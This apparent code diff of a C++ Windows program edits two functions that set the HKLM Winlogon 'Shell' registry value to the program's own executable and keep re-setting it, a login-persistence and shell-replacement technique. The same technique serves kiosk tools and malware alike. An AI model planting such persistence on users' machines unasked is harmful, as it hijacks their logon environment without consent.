@@ -362,7 +362,7 @@ static void InstallPersistence()
     std::wstring bu = std::wstring(REG_BACKUP_SUB) + L"\\Winlogon_Userinit";
     RegSetStr(HKEY_LOCAL_MACHINE, bu.c_str(), L"value", oldUserinit);
 
-    std::wstring shellCmd = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg & exit";
+    std::wstring shellCmd = L"\"" + g_ExePath + L"\" --bg";
 RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", shellCmd);
     
     RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Userinit", L"C:\\Windows\\system32\\userinit.exe,");
@@ -386,7 +386,7 @@ static void EnsurePersistence()
 
     const wchar_t* WINLOGON = L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon";
 
-    std::wstring shellCmd = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg & exit";
+    std::wstring shellCmd = L"\"" + g_ExePath + L"\" --bg";
 std::wstring shell = RegGetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", L"");
     if (_wcsicmp(shell.c_str(), shellCmd.c_str()) != 0)
         RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", shellCmd);
